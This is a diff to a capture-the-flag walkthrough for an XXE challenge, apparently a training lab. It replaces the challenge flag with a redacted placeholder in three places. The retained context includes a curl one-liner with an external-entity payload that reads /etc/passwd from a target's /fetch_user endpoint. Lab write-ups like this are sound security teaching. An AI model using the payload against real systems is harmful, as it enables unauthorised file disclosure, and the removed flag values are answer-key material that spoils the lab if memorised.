@@ -167,7 +167,7 @@ curl -s -m 10 -X POST -H "Content-Type: application/xml" \
 Expected output:
 
 ```text
-<user><id>safctf{960c0e8a73c24bd9b1aee314ded96157}
+<user><id>safctf{REDACTED}
 </id>...
 ```
 
@@ -186,7 +186,7 @@ Expected output:
 The flag appears inside the `<id>` element of the XML response to `/fetch_user`:
 
 ```
-safctf{960c0e8a73c24bd9b1aee314ded96157}
+safctf{REDACTED}
 ```
 
 Copy it from the curl output or from Burp.
@@ -236,7 +236,7 @@ turn external entity resolution off.
   do not know the filename.
 - Save to your cheatsheet:
   `curl -s -X POST -H "Content-Type: application/xml" --data '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><request><id>&xxe;</id></request>' http://TARGET/fetch_user`
-- **Flag:** `safctf{960c0e8a73c24bd9b1aee314ded96157}`
+- **Flag:** `safctf{REDACTED}`
 
 You just learned to look *at the parser*, not just the page — that instinct finds bugs
 most testers miss.
